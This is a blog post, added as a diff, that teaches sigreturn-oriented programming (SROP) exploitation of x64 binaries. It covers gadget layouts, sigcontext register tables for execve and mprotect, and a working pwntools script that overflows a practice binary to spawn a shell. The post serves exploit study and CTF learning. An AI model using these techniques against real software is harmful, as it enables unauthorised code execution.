@@ -1,0 +1,334 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Exploit a binary with SigReturn Oriented Programming (SROP) :: Rog3rSm1th — blog</title>
+  <meta name="description" content="Some cool techniques you can use to create SROP exploits">
+  <meta property="og:description" content="Some cool techniques you can use to create SROP exploits">
+  <meta property="og:title" content="Exploit a binary with SigReturn Oriented Programming (SROP) :: Rog3rSm1th — blog">
+  <meta property="og:site_name" content="Rog3rSm1th">
+  <meta property="og:type" content="article">
+  <meta property="article:published_time" content="2021-06-10">
+  <link rel="canonical" href="https://Rog3rSm1th.github.io/posts/sigreturn-oriented-programming.html">
+  <link rel="icon" href="../img/favicon.ico" sizes="any">
+  <link rel="apple-touch-icon" href="../img/apple-touch-icon.png">
+  <link rel="alternate" type="application/rss+xml" href="../index.xml" title="Rog3rSm1th">
+  <link rel="stylesheet" href="../style.css">
+</head>
+<body>
+  <header class="top">
+<p><a href="../index.html">antonin</a></p>
+<nav><a href="../index.html#about">about</a> <a href="../index.html#projects">projects</a> <a href="../index.html#archive">archive</a></nav>
+</header>
+  <main>
+<article>
+<h1>Exploit a binary with SigReturn Oriented Programming (SROP)</h1>
+<p class="excerpt">Some cool techniques you can use to create SROP exploits</p>
+<p class="meta"><time datetime="2021-06-10">2021-06-10</time></p>
+
+<p>If you’re interested in binary exploitation, you may have heard of SROP (Sigreturn Oriented Programming), a technique that leverages a program’s signal handling mechanism to take control of its execution flow.</p>
+
+<p>Since it was first presented at the 35th <em>IEEE Symposium on Security and Privacy</em> in 2014, SROP has been the subject of several papers and numerous CTF challenges. However, it remains difficult to find a comprehensive paper on the topic. In this article, we will cover (probably not exhaustively) the different ways to exploit an x64 binary using SROP.</p>
+
+<p>Table of contents:</p>
+
+<ol>
+<li><a href="#-how-does-it-works">How does it work?</a></li>
+<li><a href="#-why-using-this-technique">Why use this technique?</a></li>
+<li><a href="#-the-different-ways-to-set-the-eax-register-to-0xf">The different ways to set <code>eax</code> to <code>0xf</code></a></li>
+<li><a href="#-exemples-of-custom-sigcontexts">Examples of custom sigcontexts</a></li>
+</ol>
+
+<h2 id="-how-does-it-works">How does it work?</h2>
+
+<p>To understand SROP, we must first understand what happens when a <a href="https://en.wikipedia.org/wiki/Signal_(IPC)">signal</a> occurs in a Unix-like system.</p>
+
+<h3 id="-what-happens-when-a-signal-occurs">What happens when a signal occurs</h3>
+
+<ol>
+<li>The <em>kernel</em> pauses the process in order to jump to a routine that will handle the signal.</li>
+<li>To safely resume execution after the handler, the context of the process (registers, flags, instruction pointer, stack pointer…) is saved on the <em>stack</em>, in a <a href="https://github.com/torvalds/linux/blob/master/arch/x86/include/uapi/asm/sigcontext.h"><code>sigcontext</code> structure</a>.</li>
+<li>Once the handler is finished, <code>sigreturn()</code> is called: the context is restored from the stack and the saved values are removed.</li>
+</ol>
+
+<figure><img src="../img/signal-handling.png" alt="Handling of a signal: the context is saved, then restored" width="1472" height="438" loading="lazy"><figcaption>Handling of a signal: the context is saved, then restored</figcaption></figure>
+
+<figure><img src="../img/sigcontext.png" alt="The signal frame saved on the stack" width="170" height="550" loading="lazy"><figcaption>The signal frame saved on the stack, including the sigcontext</figcaption></figure>
+
+<p>We can use this mechanism to exploit a binary. For a good SROP, we need three things:</p>
+
+<ul>
+<li>A <em>buffer overflow</em> vulnerability</li>
+<li>A way to put the value <code>0xf</code>, the <code>sigreturn</code> syscall number, into the <code>eax</code> register</li>
+<li>A <code>syscall; ret</code> gadget</li>
+</ul>
+
+<h2 id="-why-using-this-technique">Why use this technique?</h2>
+
+<ul>
+<li>It lets you build an exploit with a very limited number of <em>ROP gadgets</em>.</li>
+<li>It’s much easier to control the execution context (the state of the registers) than with classical <em>ROP</em>.</li>
+<li>SROP exploits are usually portable across different binaries with little or no effort.</li>
+<li>Because we can.</li>
+</ul>
+
+<h2 id="-the-different-ways-to-set-the-eax-register-to-0xf">The different ways to set <code>eax</code> to <code>0xf</code></h2>
+
+<h3 id="the-trivial-case-we-have-a-mov-eax-0xf-gagdet">The trivial case: a <code>mov eax, 0xf</code> gadget</h3>
+
+<p>This is the simplest case: the gadget places <code>0xf</code> into <code>eax</code> in a single step, with no need to chain gadgets.</p>
+
+<p>We start by searching for the gadgets in the binary with <a href="https://github.com/JonathanSalwan/ROPgadget">ROPgadget</a>:</p>
+
+<div class="code"><pre tabindex="0"><code class="language-text">$ ~ ROPgadget --binary trivial
+Gadgets information
+============================================================
+[...]
+0x0000000000001139 : syscall ; ret
+[...]
+0x0000000000001143 : mov eax, 0xf ; ret
+[...]
+</code></pre></div>
+
+<p>With these two gadgets, building an exploit becomes very simple. Here is its structure:</p>
+
+<div class="scroll" tabindex="0"><table>
+<tbody>
+<tr>
+<td>Padding until we reach the saved <code>rip</code></td>
+</tr>
+<tr>
+<td>Address of the <code>mov eax, 0xf; ret</code> gadget (<code>0x0000000000001143</code>)</td>
+</tr>
+<tr>
+<td>Address of the <code>syscall; ret</code> gadget (<code>0x0000000000001139</code>)</td>
+</tr>
+<tr>
+<td>Sigcontext structure with the desired parameters</td>
+</tr>
+</tbody>
+</table></div>
+
+<h3 id="using-thepop-eax-ret-gadget">Using the <code>pop rax; ret</code> gadget</h3>
+
+<p>In this variant of the previous case, it is still rather simple to put <code>0xf</code> into <code>rax</code> (on x64, <code>pop</code> always works on the full 64-bit register):</p>
+
+<div class="code"><pre tabindex="0"><code class="language-text">$ ~ ROPgadget --binary pop_rax
+Gadgets information
+============================================================
+[...]
+0x000000000040101b : syscall ; ret
+[...]
+0x0000000000401020 : pop rax ; ret
+[...]
+</code></pre></div>
+
+<p>Here is the structure of our exploit:</p>
+
+<div class="scroll" tabindex="0"><table>
+<tbody>
+<tr>
+<td>Padding until we reach the saved <code>rip</code></td>
+</tr>
+<tr>
+<td>Address of the <code>pop rax; ret</code> gadget (<code>0x0000000000401020</code>)</td>
+</tr>
+<tr>
+<td><code>0xf</code> (<em>sigreturn syscall</em> number)</td>
+</tr>
+<tr>
+<td>Address of the <code>syscall; ret</code> gadget (<code>0x000000000040101b</code>)</td>
+</tr>
+<tr>
+<td>Sigcontext structure with the desired parameters</td>
+</tr>
+</tbody>
+</table></div>
+
+<p>And an example of a Python 2 exploit using pwntools, by <a href="https://github.com/mishrasunny174">mishrasunny174</a>:</p>
+
+<div class="code"><pre tabindex="0"><code class="language-python"><span class="c">#!/usr/bin/env python2</span>
+<span class="k">from</span> pwn <span class="k">import</span> <span class="k">*</span>
+context<span class="k">.</span>arch <span class="k">=</span> <span class="s">'amd64'</span>
+offset <span class="k">=</span> <span class="n">0x48</span>
+padding <span class="k">=</span> <span class="s">'A'</span><span class="k">*</span>offset
+pop_rax <span class="k">=</span> <span class="n">0x0000000000401020</span> <span class="c">#pop rax, ret gadget</span>
+syscall <span class="k">=</span> <span class="n">0x000000000040101b</span> <span class="c">#syscall gadget</span>
+bin_sh <span class="k">=</span> <span class="n">0x0000000000402000</span> <span class="c">#bin_sh location in binary</span>
+p <span class="k">=</span> process(<span class="s">'./srop'</span>)
+payload <span class="k">=</span> padding
+payload <span class="k">+=</span> p64(pop_rax)
+payload <span class="k">+=</span> p64(<span class="n">15</span>)
+payload <span class="k">+=</span> p64(syscall)
+frame <span class="k">=</span> SigreturnFrame()
+frame<span class="k">.</span>rax <span class="k">=</span> constants<span class="k">.</span>SYS_execve
+frame<span class="k">.</span>rdi <span class="k">=</span> bin_sh
+frame<span class="k">.</span>rip <span class="k">=</span> syscall
+payload <span class="k">+=</span> str(frame)
+p<span class="k">.</span>sendline(payload)
+p<span class="k">.</span>interactive()
+</code></pre></div>
+
+<p>Its author uses the string <code>/bin/sh</code> present in the binary, passing it to <code>execve</code> via the <code>rdi</code> register, but many other methods are possible.</p>
+
+<h3 id="use-the-read-syscall-to-set-the-eax-register-to-0xf">Using the <code>read</code> syscall</h3>
+
+<p>Interestingly, the <code>read</code> syscall stores the number of bytes read in <code>eax</code>. There are two ways to use it to set <code>eax</code> to <code>0xf</code>. Both assume that, when the syscall runs, <code>rdi</code> is <code>0</code> (stdin), <code>rsi</code> points to a writable buffer and <code>rdx</code> is at least 15.</p>
+
+<h4 id="using-the-mov-eax-0x0-gadget">With the <code>mov eax, 0x0</code> gadget</h4>
+
+<div class="scroll" tabindex="0"><table>
+<tbody>
+<tr>
+<td>Padding until we reach the saved <code>rip</code></td>
+</tr>
+<tr>
+<td>Address of the <code>mov eax, 0x0; ret</code> gadget</td>
+</tr>
+<tr>
+<td>Address of the <code>syscall; ret</code> gadget</td>
+</tr>
+</tbody>
+</table></div>
+
+<p>We then send a 15-byte string (<code>0xf</code> in hexadecimal) to the binary, which places <code>0xf</code> in <code>eax</code>. And finally:</p>
+
+<div class="scroll" tabindex="0"><table>
+<tbody>
+<tr>
+<td>Address of the <code>syscall; ret</code> gadget</td>
+</tr>
+<tr>
+<td>Sigcontext structure with the desired parameters</td>
+</tr>
+</tbody>
+</table></div>
+
+<h4 id="using-the-pop-eax-gadget">With the <code>pop rax</code> gadget</h4>
+
+<div class="scroll" tabindex="0"><table>
+<tbody>
+<tr>
+<td>Padding until we reach the saved <code>rip</code></td>
+</tr>
+<tr>
+<td>Address of the <code>pop rax; ret</code> gadget</td>
+</tr>
+<tr>
+<td><code>0x0</code> (<code>read</code> syscall number)</td>
+</tr>
+<tr>
+<td>Address of the <code>syscall; ret</code> gadget</td>
+</tr>
+</tbody>
+</table></div>
+
+<p>We then send a 15-byte string to the binary, which places <code>0xf</code> in <code>eax</code>. And finally:</p>
+
+<div class="scroll" tabindex="0"><table>
+<tbody>
+<tr>
+<td>Address of the <code>syscall; ret</code> gadget</td>
+</tr>
+<tr>
+<td>Sigcontext structure with the desired parameters</td>
+</tr>
+</tbody>
+</table></div>
+
+<h2 id="-exemples-of-custom-sigcontexts">Examples of custom sigcontexts</h2>
+
+<p>Once you know how to call the <code>sigreturn</code> syscall, you need to get a <strong>shell</strong> through the context that will be restored from the stack. Besides the registers below, the frame must also hold a valid <code>cs</code> (<code>0x33</code> for 64-bit code); pwntools’ <code>SigreturnFrame</code> sets it for you.</p>
+
+<h3 id="if-the-binary-contains-the-binsh-string">If the binary contains the <code>/bin/sh</code> string</h3>
+
+<p>The idea is to call <code>execve</code> (syscall <code>0x3b</code>, 59 in decimal) with the string <code>/bin/sh</code> as a parameter, which gives us a shell. The string can either be present in the binary or be written to a memory area whose address you know.</p>
+
+<div class="scroll" tabindex="0"><table>
+<thead>
+<tr>
+<th>Register</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>rip</code></td>
+<td>Address of the <code>syscall</code> instruction</td>
+</tr>
+<tr>
+<td><code>rax</code></td>
+<td><code>0x3b</code> (<code>execve</code> syscall)</td>
+</tr>
+<tr>
+<td><code>rdi</code></td>
+<td>Address of <code>/bin/sh</code></td>
+</tr>
+<tr>
+<td><code>rsi</code></td>
+<td><code>0x0</code> (NULL)</td>
+</tr>
+<tr>
+<td><code>rdx</code></td>
+<td><code>0x0</code> (NULL)</td>
+</tr>
+</tbody>
+</table></div>
+
+<h3 id="use-mprotect">Using <code>mprotect</code></h3>
+
+<blockquote><p><code>mprotect</code>: set protection on a region of memory.</p></blockquote>
+
+<p>We use <code>mprotect</code> to make a memory area of our choice executable and writable, so that a <em>shellcode</em> can run there. We then shift the stack to that area, so we can easily write data to it: <code>rsp</code> is set to an address containing the entry point of the program, to ensure a normal <em>control flow</em>. We can then redirect the program to the shellcode, which will be executed despite the <em>NX protection</em>.</p>
+
+<div class="scroll" tabindex="0"><table>
+<thead>
+<tr>
+<th>Register</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>rax</code></td>
+<td><code>0xa</code> (<code>mprotect</code> syscall)</td>
+</tr>
+<tr>
+<td><code>rdi</code></td>
+<td>Shellcode address (page-aligned)</td>
+</tr>
+<tr>
+<td><code>rsi</code></td>
+<td>Size (e.g. <code>0x1000</code>)</td>
+</tr>
+<tr>
+<td><code>rdx</code></td>
+<td><code>0x7</code> (mode <code>rwx</code>)</td>
+</tr>
+<tr>
+<td><code>rsp</code></td>
+<td>Address containing the entry point (new stack)</td>
+</tr>
+<tr>
+<td><code>rip</code></td>
+<td>Address of the <code>syscall; ret</code> gadget</td>
+</tr>
+</tbody>
+</table></div>
+
+<h2 id="-to-go-further">To go further</h2>
+
+<ul>
+<li><a href="https://en.wikipedia.org/wiki/Sigreturn-oriented_programming">Wikipedia article about SROP</a></li>
+<li><a href="https://hackmd.io/@imth/SROP">A write-up of the Minipwn challenge from the 2019 TheManyHatsClub CTF</a></li>
+<li><a href="https://ieeexplore.ieee.org/stamp/stamp.jsp?tp=&amp;arnumber=6956568">Erik Bosman’s article</a></li>
+</ul>
+
+<h2 id="-thanks-for-reading">Thanks for reading!</h2>
+
+<p>For more information or suggestions, you can contact me at <a href="mailto:r0g3r5@protonmail.com">r0g3r5@protonmail.com</a>, or on <a href="https://x.com/rgrsmth">X</a>.</p>
+</article>
+  </main>
+</body>
+</html>
